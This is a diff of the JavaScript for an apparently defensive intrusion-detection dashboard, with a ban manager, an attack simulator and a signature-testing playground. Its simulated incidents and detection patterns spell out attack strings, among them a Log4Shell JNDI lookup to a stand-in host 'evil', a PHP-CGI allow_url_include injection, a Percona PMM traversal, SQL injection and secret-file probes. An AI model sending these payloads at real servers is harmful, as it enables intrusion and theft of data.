+          <div class="auth-metric"><div class="m-lbl">CVE / EPSS</div><div class="mono" style="font-weight:700;color:var(--amber);margin-top:3px;">${esc(inc.cve)} (${esc(inc.epss)})</div></div>
+          <div class="auth-metric" style="grid-column:span 2;"><div class="m-lbl">Source Attribution / GeoIP</div><div class="mono" style="font-weight:700;color:var(--teal);margin-top:3px;">${cFlag(inc.country || 'LOG')} ${esc(inc.country || 'LOG')} — ${esc(inc.countrySrc || 'bot-net.ipset.txt (Offline Log)')}</div></div>
+        </div>
+        <div>
+          <div class="muted" style="font-size:11.5px;font-weight:700;margin-bottom:5px;">MATCHED SIGNATURE FRAGMENT</div>
+          <div class="code-box"><span class="hl-hit">${esc(inc.matchedPart)}</span></div>
+        </div>
+        <div>
+          <div class="muted" style="font-size:11.5px;font-weight:700;margin-bottom:5px;">RAW PAYLOAD / REQUEST CAPTURE</div>
+          <div class="code-box">${esc(inc.raw)}</div>
+        </div>
+        <div>
+          <div class="muted" style="font-size:11.5px;font-weight:700;margin-bottom:5px;">ENFORCEMENT ACTION</div>
+          <div class="code-box" style="color:var(--teal);">${esc(inc.action)}</div>
+        </div>
+      `;
+      $('drawerBg').classList.add('open');
+      $('forensicDrawer').classList.add('open');
+    }
+
+    function closeForensic() {
+      $('drawerBg').classList.remove('open');
+      $('forensicDrawer').classList.remove('open');
+    }
+    $('btnCloseDrawer').addEventListener('click', closeForensic);
+    $('drawerBg').addEventListener('click', closeForensic);
+
+    $('drBanIp').addEventListener('click', () => {
+      if (!activeForensic) return;
+      state.bans.unshift({ ip: activeForensic.ip, type: 'IPv4', src: 'Forensic Action', reason: activeForensic.title, ttl: 'Permanent' });
+      renderBans(); renderKPIs(); closeForensic();
+      toast('IP заблокирован на всём кластере: ' + activeForensic.ip);
+    });
+    $('drBanCidr').addEventListener('click', () => {
+      if (!activeForensic) return;
+      const cidr = activeForensic.ip.split('.').slice(0, 3).join('.') + '.0/24';
+      state.bans.unshift({ ip: cidr, type: 'CIDR /24', src: 'Forensic /24 Ban', reason: activeForensic.title, ttl: 'Permanent' });
+      renderBans(); renderKPIs(); closeForensic();
+      toast('Подсеть заблокирована в @blocked_v4: ' + cidr);
+    });
+    $('drAuditRule').addEventListener('click', () => {
+      if (!activeForensic) return;
+      const sig = state.signatures.find((s) => s.id === activeForensic.sigId);
+      if (sig) sig.mode = 'audit';
+      renderSignatures(); closeForensic();
+      toast(`Сигнатура ${activeForensic.sigId} переведена в Audit (без бана)`);
+    });
+    $('drWhitelist').addEventListener('click', () => {
+      if (!activeForensic) return;
+      state.bans = state.bans.filter((b) => b.ip !== activeForensic.ip);
+      renderBans(); renderKPIs(); closeForensic();
+      toast(`IP ${activeForensic.ip} добавлен в Trusted Whitelist и разбанен`);
+    });
+
+    // ==================== POSTURE & SIMULATOR ====================
+    function toggleUnderAttack(forceVal) {
+      underAttack = forceVal !== undefined ? forceVal : !underAttack;
+      document.body.classList.toggle('under-attack', underAttack);
+      const btn = $('btnPosture');
+      btn.classList.toggle('attack', underAttack);
+      $('postureDot').className = underAttack ? 'dot rose' : 'dot teal';
+      $('postureLabel').textContent = underAttack ? 'UNDER ATTACK — SMOKESCREEN GUARD' : 'POSTURE: CALM';
+      $('kpiPps').textContent = underAttack ? '~142,400 pps mitigated' : '~310 pps blocked';
+      $('waveTitle').textContent = underAttack
+        ? 'ACTIVE DDOS WAVE (142k pps / 4,820 IPs) — шум свёрнут, VIP-канал эксплойтов защищён!'
+        : 'Фоновая волна сканирования агрегирована (Anti-Log-Flooding активен)';
+      $('waveSub').textContent = underAttack
+        ? 'Count-Min Sketch держит 100% точность при IP-спуфинге • Редкие L7/CVE помечаются SMOKESCREEN SUSPECT'
+        : '412 шумовых UDP/SYN-сканов свёрнуты в Count-Min Sketch • 0 потерь в VIP-канале критических CVE';
+      toast(underAttack ? 'Режим UNDER ATTACK активен: Smokescreen Guard включён!' : 'Штатный режим CALM восстановлен');
+    }
+
+    $('btnPosture').addEventListener('click', () => toggleUnderAttack());
+    $('btnToggleAttack2').addEventListener('click', () => toggleUnderAttack(true));
+    $('btnOpenSim').addEventListener('click', () => { goScreen('overview'); toast('Выберите сценарий в нижней панели Симулятора атак'); });
+
+    function flashMapNode(nodeId) {
+      const idx = nodeId === 'edge-eu-1' ? 1 : (nodeId === 'edge-us-2' ? 2 : 3);
+      const rect = $('svgNode' + idx);
+      const dot = $('svgDot' + idx);
+      if (!rect || !dot) return;
+      rect.setAttribute('stroke', '#fb7185');
+      dot.setAttribute('fill', '#fb7185');
+      setTimeout(() => {
+        rect.setAttribute('stroke', '#00d4aa');
+        dot.setAttribute('fill', '#00d4aa');
+      }, 1400);
+    }
+
+    document.querySelectorAll('[data-sim]').forEach((btn) => {
+      btn.addEventListener('click', () => {
+        const sc = btn.dataset.sim;
+        const t = nowTime();
+        const ip = '185.220.101.' + (Math.floor(Math.random() * 190) + 20);
+        const simCountries = { nemesiis: 'LOG', pmm: 'LOG', flashcall: 'LOG', react2shell: 'CN', log4shell: 'BR', dpi_udp: 'DE', honeytoken: 'VN', smokescreen: 'US' };
+        const cc = simCountries[sc] || 'CN';
+        let inc;
+        if (sc === 'nemesiis') {
+          inc = { id: 'atk_' + Date.now(), time: t, node: 'web-prod-1', proto: 'HTTP', sev: 'CRIT', ip: '103.127.30.251', country: cc, countrySrc: 'bot-net.ipset.txt (80 IPs)', sigId: 'SIG-KEV-2026-142748', cve: 'CVE-2026-142748', kev: true, epss: '0.96', mitre: 'T1190', smokescreen: underAttack, title: 'NemesIIS ASP.NET RCE (Log Replay)', target: 'GET /(X(A))/:%E2%80%9D,1)%E2%80%A8End%20Sub', matchedPart: '/(X(A))/ + %E2%80%A8 + End Sub', raw: 'GET /(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub HTTP/1.1', action: 'VIP_LANE + instant_ban + cluster_sync' };
+        } else if (sc === 'pmm') {
+          inc = { id: 'atk_' + Date.now(), time: t, node: 'web-prod-1', proto: 'HTTP', sev: 'CRIT', ip: '1.0.128.119', country: cc, countrySrc: 'bot-net.ipset.txt (38,260 IPs)', sigId: 'SIG-KEV-2023-34409', cve: 'CVE-2023-34409', kev: true, epss: '0.89', mitre: 'T1190', smokescreen: true, title: 'Percona PMM Traversal (Log Replay)', target: 'POST /graph/%2e%2e/v1/management/Actions/Get', matchedPart: '/graph/%2e%2e/v1/management/', raw: 'POST /graph/%2e%2e/v1/management/Actions/Get HTTP/1.1\nUser-Agent: curl/8', action: 'decoded_traversal + instant_ban + cluster_sync' };
+        } else if (sc === 'flashcall') {
+          inc = { id: 'atk_' + Date.now(), time: t, node: 'web-prod-1', proto: 'BEHAVIOR', sev: 'HIGH', ip: '1.55.204.59', country: cc, countrySrc: 'bot-net.ipset.txt (2,751 IPs)', sigId: 'SIG-BEH-FLASH-01', cve: 'BUSINESS-LOGIC', kev: false, epss: '—', mitre: 'T1110', smokescreen: underAttack, title: 'Flash-Call / OTP Abuse (Log Replay)', target: 'POST /send_flash_call', matchedPart: 'rate > 3/60s + status 500/422', raw: 'POST /send_flash_call HTTP/1.1\nReferer: https://my.pinspb.ru/login', action: 'behavioral_rate_limit + strike -> ban' };
+        } else if (sc === 'react2shell') {
+          inc = { id: 'atk_' + Date.now(), time: t, node: 'web-prod-1', proto: 'HTTP', sev: 'CRIT', ip, country: cc, countrySrc: 'Header X-Src-Country', sigId: 'SIG-KEV-2025-55182', cve: 'CVE-2025-55182', kev: true, epss: '0.94', mitre: 'T1190', smokescreen: underAttack, title: 'React2Shell RSC Exploit (Simulated)', target: 'POST /', matchedPart: 'Next-Action: 40a1b2c3', raw: `POST / HTTP/1.1\nX-Src-Country: ${cc}\nNext-Action: 40a1b2c3`, action: 'decoy_tarpit + nftables + cluster_sync' };
+        } else if (sc === 'log4shell') {
+          inc = { id: 'atk_' + Date.now(), time: t, node: 'web-prod-1', proto: 'HTTP', sev: 'CRIT', ip, country: cc, countrySrc: 'CF-IPCountry', sigId: 'SIG-KEV-2021-44228', cve: 'CVE-2021-44228', kev: true, epss: '0.97', mitre: 'T1190', smokescreen: underAttack, title: 'Log4Shell JNDI Payload (Simulated)', target: 'GET /', matchedPart: '${jndi:ldap://...}', raw: `GET / HTTP/1.1\nCF-IPCountry: ${cc}\nUser-Agent: \${jndi:ldap://evil/Exploit}`, action: 'decoy_tarpit + nftables + cluster_sync' };
+        } else if (sc === 'dpi_udp') {
+          inc = { id: 'atk_' + Date.now(), time: t, node: 'edge-eu-1', proto: 'UDP', sev: 'CRIT', ip, country: cc, countrySrc: 'MaxMind MMDB (0.08µs)', sigId: 'SIG-UDP-DPI-001', cve: 'DPI-ACTIVE', kev: false, epss: '—', mitre: 'T1595', smokescreen: underAttack, title: '148B Active DPI Probe (Simulated)', target: 'UDP :51821', matchedPart: 'Len=148B Type=1', raw: '01 00 00 00 de ad be ef ... (148 bytes)', action: 'mimic_quic_h3 + auto_blocked_ip' };
+        } else if (sc === 'honeytoken') {
+          inc = { id: 'atk_' + Date.now(), time: t, node: 'web-prod-1', proto: 'AUTH', sev: 'CRIT', ip, country: cc, countrySrc: 'MaxMind MMDB (0.08µs)', sigId: 'SIG-AUTH-CANARY-01', cve: 'HONEYTOKEN', kev: false, epss: '—', mitre: 'T1110', smokescreen: underAttack, title: 'Canary Honeytoken «root» (Simulated)', target: '/api/v1/auth/login', matchedPart: 'login="root"', raw: '{"login":"root","password":"***"}', action: 'honeytoken_trap + instant_ban' };
+        } else {
+          toggleUnderAttack(true);
+          inc = { id: 'atk_' + Date.now(), time: t, node: 'edge-us-2', proto: 'HTTP', sev: 'CRIT', ip, country: cc, countrySrc: 'MaxMind MMDB (0.08µs)', sigId: 'SIG-KEV-2024-4577', cve: 'CVE-2024-4577', kev: true, epss: '0.95', mitre: 'T1190', smokescreen: true, title: 'Hidden PHP-CGI RCE Behind DDoS Wave', target: 'GET /index.php?-d+allow_url_include=1', matchedPart: 'allow_url_include=1 [SMOKESCREEN]', raw: 'GET /index.php?-d+allow_url_include=1 HTTP/1.1', action: 'VIP_LANE + nftables + cluster_sync' };
+        }
+
+        const cEntry = state.countries.find((x) => x.code === cc);
+        if (cEntry) { cEntry.probes += underAttack ? 64 : 8; cEntry.bans += 1; }
+
+        state.incidents.unshift(inc);
+        state.logs.unshift({ id: inc.id, time: t, tag: 'CRIT', cls: 'is-crit', node: inc.node, country: cc, ip: inc.ip, proto: inc.proto, msg: `${inc.target} — ${inc.title}` });
+        state.logs.unshift({ id: inc.id + '_n', time: t, tag: 'NFT', cls: 'is-shield', node: 'control-eu', country: cc, ip: inc.ip, proto: 'L4', msg: `BATCH +1 -> @blocked_v4 + PUSH DELTA -> ALL 3 NODES` });
+        state.bans.unshift({ ip: inc.ip, country: cc, type: 'IPv4', src: 'Cluster (' + inc.node + ')', reason: inc.title, ttl: '59m 59s' });
+        dropsCount += underAttack ? 1840 : 12;
+
+        flashMapNode(inc.node);
+        renderAll();
+        renderWorldGeoMap(cc);
+        setTimeout(() => renderWorldGeoMap(), 1500);
+        toast(`Симуляция [${cFlag(cc)} ${cc}]: ${inc.title} → заблокирован на всех нодах!`);
+      });
+    });
+
+    // Cluster SVG click filter
+    document.querySelectorAll('.map-node').forEach((g) => {
+      g.addEventListener('click', () => {
+        const n = g.dataset.node;
+        nodeFilter = (n === 'all' || nodeFilter === n) ? null : n;
+        renderVipIncidents();
+      });
+    });
+
+    // ==================== IPSET SUBTABS & BATCH EDITOR ====================
+    document.querySelectorAll('[data-ipset-tab]').forEach((btn) => {
+      btn.addEventListener('click', () => {
+        document.querySelectorAll('[data-ipset-tab]').forEach((b) => b.classList.remove('active'));
+        btn.classList.add('active');
+        ['blacklist', 'feeds', 'whitelist'].forEach((t) => $('ipset-' + t).classList.toggle('hidden', t !== btn.dataset.ipsetTab));
+      });
+    });
+
+    function parseBatchPreview() {
+      const lines = $('batchInput').value.split(/[\r\n,]+/).map((x) => x.trim()).filter(Boolean);
+      const valid = [], wl = [], inv = [];
+      lines.forEach((raw) => {
+        const item = raw.split(/\s+/)[0];
+        if (!/^(\d{1,3}\.){3}\d{1,3}(\/\d{1,2})?$/.test(item)) { inv.push(item); return; }
+        if (item.startsWith('127.') || item.startsWith('10.') || item.startsWith('192.168.') || item.startsWith('203.0.113.')) { wl.push(item); return; }
+        valid.push(item);
+      });
+      $('batchPreview').innerHTML = `<span>К бану: <strong style="color:var(--rose);">${valid.length}</strong> • Whitelist skip: <strong style="color:var(--teal);">${wl.length}</strong> • Ошибок: <strong style="color:var(--amber);">${inv.length}</strong></span>`;
+      return { valid, wl, inv };
+    }
+    $('batchInput').addEventListener('input', parseBatchPreview);
+    $('btnApplyBatch').addEventListener('click', () => {
+      const { valid, wl } = parseBatchPreview();
+      if (!valid.length) { toast('Нет валидных внешних IP/CIDR для блокировки'); return; }
+      const reason = $('batchReason').value.trim() || 'Manual batch';
+      const dur = parseInt($('batchDur').value, 10) || 0;
+      valid.forEach((ip) => {
+        state.bans.unshift({ ip, type: ip.includes('/') ? 'CIDR' : 'IPv4', src: 'Manual Batch', reason, ttl: dur === 0 ? 'Permanent' : dur + 's' });
+      });
+      $('batchInput').value = '';
+      parseBatchPreview();
+      renderBans(); renderKPIs();
+      toast(`Пакетно заблокировано: ${valid.length} (защищено Whitelist: ${wl.length})`);
+    });
+
+    $('btnRefreshFeeds').addEventListener('click', () => toast('Threat IP Feeds синхронизированы (0 ошибок, SHA-256 OK)'));
+
+    // ==================== SIGNATURE PLAYGROUND ====================
+    document.querySelectorAll('[data-pg]').forEach((b) => {
+      b.addEventListener('click', () => { $('pgInput').value = b.dataset.pg.replace(/\\n/g, '  '); runPlayground(); });
+    });
+    function runPlayground() {
+      const v = $('pgInput').value;
+      const lv = v.toLowerCase();
+      let html = '';
+      if (lv.includes('/src/') || lv.includes('/raw/') || lv.includes('/blob/')) {
+        html = `<span class="badge b-teal">PASS / EXCLUDED</span> <span class="muted">Сработало исключение Git-репозитория (<code>/src/</code>) — 0% ложного срабатывания (0.02 ms)</span>`;
+      } else if (lv.includes('(x(a))') || lv.includes('%e2%80%a8') || lv.includes('end%20sub')) {
+        html = `<span class="badge b-crit">MATCH</span> <span class="badge b-kev">CISA KEV</span> <strong class="mono" style="color:var(--sky);">SIG-KEV-2026-142748</strong> (NemesIIS ASP.NET RCE) • Matched: <span class="hl-hit">/(X(A))/ + %E2%80%A8</span> • Latency: <span class="mono" style="color:var(--teal);">0.02 ms</span> • Action: <strong>Instant Ban (80 IPs in log)</strong>`;
+      } else if (lv.includes('/graph/%2e%2e') || lv.includes('/v1/management/')) {
+        html = `<span class="badge b-crit">MATCH</span> <span class="badge b-kev">CISA KEV</span> <strong class="mono" style="color:var(--sky);">SIG-KEV-2023-34409</strong> (Percona PMM Traversal) • Matched: <span class="hl-hit">/graph/%2e%2e/v1/management/</span> • Latency: <span class="mono" style="color:var(--teal);">0.02 ms</span> • Action: <strong>Instant Ban (38,260 IPs in log)</strong>`;
+      } else if (lv.includes('extractvalue') || lv.includes('union select') || lv.includes('sleep(')) {
+        html = `<span class="badge b-crit">MATCH</span> <strong class="mono" style="color:var(--sky);">SIG-CRS-942100</strong> (OWASP CRS SQLi) • Matched: <span class="hl-hit">EXTRACTVALUE</span> • Latency: <span class="mono" style="color:var(--teal);">0.03 ms</span> • Action: <strong>Instant Ban (4,050 IPs in log)</strong>`;
+      } else if (lv.includes('.php.bak') || lv.includes('.php.inc') || lv.includes('.php~') || lv.includes('/.git/config')) {
+        html = `<span class="badge b-high">MATCH</span> <strong class="mono" style="color:var(--sky);">SIG-HTTP-BAK-01</strong> (PHP Backup / Secret Leak) • Latency: <span class="mono" style="color:var(--teal);">0.01 ms</span> • Action: <strong>Instant Ban (518 IPs in log)</strong>`;
+      } else if (lv.startsWith('connect ')) {
+        html = `<span class="badge b-high">MATCH</span> <strong class="mono" style="color:var(--sky);">SIG-HTTP-CONNECT</strong> (Open-Proxy CONNECT Probe) • Latency: <span class="mono" style="color:var(--teal);">0.01 ms</span> • Action: <strong>Instant Ban (32 IPs in log)</strong>`;
+      } else if (lv.includes('eval-stdin.php')) {
+        html = `<span class="badge b-crit">MATCH</span> <span class="badge b-kev">CISA KEV</span> <strong class="mono" style="color:var(--sky);">SIG-KEV-2017-9841</strong> (PHPUnit RCE) • Latency: <span class="mono" style="color:var(--teal);">0.02 ms</span> • Action: <strong>Instant Ban (195 IPs in log)</strong>`;
+      } else if (lv.includes('next-action')) {
+        html = `<span class="badge b-crit">MATCH</span> <span class="badge b-kev">CISA KEV</span> <strong class="mono" style="color:var(--sky);">SIG-KEV-2025-55182</strong> (React2Shell) • Matched: <span class="hl-hit">Next-Action</span> • Latency: <span class="mono" style="color:var(--teal);">0.03 ms</span> • Action: <strong>Instant Ban + RSC Decoy</strong>`;
+      } else if (lv.includes('${jndi:')) {
+        html = `<span class="badge b-crit">MATCH</span> <span class="badge b-kev">CISA KEV</span> <strong class="mono" style="color:var(--sky);">SIG-KEV-2021-44228</strong> (Log4Shell) • Matched: <span class="hl-hit">\${jndi:</span> • Latency: <span class="mono" style="color:var(--teal);">0.04 ms</span> • Action: <strong>Instant Ban</strong>`;
+      } else if (lv.includes('allow_url_include') || lv.includes('-d+')) {
+        html = `<span class="badge b-crit">MATCH</span> <span class="badge b-kev">CISA KEV</span> <strong class="mono" style="color:var(--sky);">SIG-KEV-2024-4577</strong> (PHP-CGI RCE) • Matched: <span class="hl-hit">allow_url_include</span> • Latency: <span class="mono" style="color:var(--teal);">0.03 ms</span>`;
+      } else if (lv.includes('/.env')) {
+        html = `<span class="badge b-crit">MATCH</span> <strong class="mono" style="color:var(--sky);">SIG-HTTP-ENV-001</strong> (/.env Secret Trap) • Latency: <span class="mono" style="color:var(--teal);">0.01 ms</span> • Action: <strong>Canary .env + Instant Ban</strong>`;
+      } else {
+        html = `<span class="badge b-teal">CLEAN</span> <span class="muted">Совпадений среди 5,420 скомпилированных сигнатур не найдено (0.04 ms)</span>`;
+      }
+      $('pgResult').innerHTML = html;
+    }
+    $('btnPgRun').addEventListener('click', runPlayground);
+    $('btnSigReload').addEventListener('click', () => toast('Bundle v2026.12.23-01 атомарно перекомпилирован в RAM (0.08s, 3/3 нод)'));
+
+    // ==================== MODALS ====================
+    document.querySelectorAll('[data-close-modal]').forEach((b) => {
+      b.addEventListener('click', () => $(b.dataset.closeModal).classList.remove('open'));
+    });
+    $('btnOpenAddAgent').addEventListener('click', () => $('agentModal').classList.add('open'));
+    $('newAgentName').addEventListener('input', () => {
+      const name = $('newAgentName').value.trim() || 'edge-node';
+      $('agentCmdPreview').textContent = `./attack-analyzer --mode agent \\\n  --agent-id ${name} \\\n  --server-url https://soc.internal:9095 \\\n  --agent-token ag_7f3c91a4b8e2019c4d6f \\\n  --firewall --iface ens160`;
+    });
+    $('btnConfirmAddAgent').addEventListener('click', () => {
+      const id = $('newAgentName').value.trim() || 'edge-new-4';
+      state.agents.push({
+        id, region: 'Custom Region', ip: '10.0.0.' + (10 + state.agents.length), status: 'Online', ping: '9ms',
+        bundle: 'v2026.12.23-01', bans: 0, policy: $('newAgentPolicy').value,
+        collectors: ['AF_PACKET', 'nftables O(1)', 'SIMD DB'], revoked: false
+      });
+      $('agentModal').classList.remove('open');
+      renderAgents(); renderKPIs();
+      toast(`Агент ${id} добавлен и автоматически внесён в кластерный Whitelist!`);
+    });
+
+    $('btnOpenCustomSig').addEventListener('click', () => $('customSigModal').classList.add('open'));
+    $('btnConfirmCustomSig').addEventListener('click', () => {
+      state.signatures.unshift({
+        id: 'SIG-CUSTOM-' + Math.floor(100 + Math.random() * 899),
+        cve: 'CUSTOM', proto: $('csProto').value, src: 'Custom',
+        name: $('csName').value.trim() || 'Custom Rule',
+        pattern: $('csPattern').value.trim() || 'custom',
+        lane: 'Standard', mode: $('csMode').value, kev: false
+      });
+      $('customSigModal').classList.remove('open');
+      renderSignatures();
+      toast('Кастомная сигнатура добавлена и раскатана на кластер!');
+    });
+
+    // ==================== FILTERS, TERMINAL & SETTINGS ====================
+    $('btnFilterRealLog')?.addEventListener('click', () => {
+      $('termSearch').value = '';
+      $('termProto').value = '';
+      $('termCountry').value = 'LOG';
+      goScreen('terminal');
+      renderTerminal();
+      toast('Показаны реальные события из bot-net.ipset.txt');
+    });
+    ['termSearch', 'termProto', 'termNode', 'termCountry'].forEach((id) => $(id).addEventListener('input', renderTerminal));
+    $('btnGeoReset').addEventListener('click', () => {
+      countryFilter = null;
+      $('termCountry').value = '';
+      renderWorldGeoMap();
+      renderVipIncidents();
+      renderTerminal();
+    });
+    ['sigSearch', 'sigSource', 'sigProto'].forEach((id) => $(id).addEventListener('input', renderSignatures));
+    $('banSearch').addEventListener('input', renderBans);
+
+    $('btnTermPause').addEventListener('click', () => {
+      termPaused = !termPaused;
+      $('btnTermPause').textContent = termPaused ? '▶ Продолжить' : '⏸ Пауза';
+      $('termLivePill').innerHTML = termPaused ? '<span class="dot amber"></span><span>Paused</span>' : '<span class="dot teal"></span><span>Streaming</span>';
+    });
+    $('btnTermClear').addEventListener('click', () => { state.logs = []; renderTerminal(); toast('Окно терминала очищено'); });
+
+    $('setTarpit').addEventListener('input', (e) => { $('tarpitVal').textContent = e.target.value + ' ms'; });
+    $('btnSaveSettings').addEventListener('click', () => toast('Конфигурация сохранена в state.json и синхронизирована по кластеру'));
+    $('btnTestTg').addEventListener('click', () => toast('📨 Тестовый VIP-алерт отправлен в Telegram (-1002389140821)'));
+
+    // Ambient live telemetry simulation while logged in
+    const ambientPool = [
+      { tag: 'CRIT', cls: 'is-crit',   node: 'web-prod-1', country: 'LOG', proto: 'HTTP',     msg: 'POST /graph/%2e%2e/v1/management/Actions/Get (CVE-2023-34409 PMM, replay)' },
+      { tag: 'WARN', cls: '',          node: 'web-prod-1', country: 'LOG', proto: 'BEHAVIOR', msg: 'POST /verify_flash_call/01a2... 422 (OTP brute, bot-net.ipset.txt)' },
+      { tag: 'CRIT', cls: 'is-crit',   node: 'web-prod-1', country: 'LOG', proto: 'HTTP',     msg: 'GET /pay_systems/arbital/sberbank?...+AND+EXTRACTVALUE (SQLi CWE-89)' },
+      { tag: 'WL',   cls: 'is-shield', node: 'web-prod-1', country: 'LOG', proto: 'HTTP',     msg: 'WHITELIST 203.0.113.0/24 protected — Grafana PMM API skipped' },
+      { tag: 'WARN', cls: '',          node: 'edge-eu-1',  country: 'CN',  proto: 'UDP',      msg: 'UDP:5060 SIP OPTIONS scanner -> mimic_quic_h3' },
+      { tag: 'SYNC', cls: 'is-shield', node: 'control-eu', country: 'DE',  proto: 'L4',       msg: 'Delta sync heartbeat OK — 3/3 agents @ v2026.12.23-01' }
+    ];
+    setInterval(() => {
+      if ($('appView').classList.contains('hidden')) return;
+      dropsCount += underAttack ? Math.floor(Math.random() * 900 + 400) : Math.floor(Math.random() * 6 + 1);
+      $('kpiDrops').textContent = dropsCount.toLocaleString('en-US');
+      const mult = underAttack ? 6 : 1;
+      $('nfFlow1').textContent = ((4200 + Math.floor(Math.random() * 240)) * mult).toLocaleString('en-US');
+      $('nfFlow2').textContent = ((6800 + Math.floor(Math.random() * 350)) * mult).toLocaleString('en-US');
+      $('nfFlow3').textContent = ((2100 + Math.floor(Math.random() * 140)) * mult).toLocaleString('en-US');
+      if (termPaused) return;
+      const sample = ambientPool[Math.floor(Math.random() * ambientPool.length)];
+      const ip = '203.0.113.' + (Math.floor(Math.random() * 220) + 10);
+      state.logs.unshift({ id: 'live_' + Date.now(), time: nowTime(), ...sample, ip });
+      if (state.logs.length > 80) state.logs.pop();
+      if ($('screen-terminal').classList.contains('active')) renderTerminal();
+    }, 2800);
+
+    runPlayground();
+  </script>
+</body>
+</html>
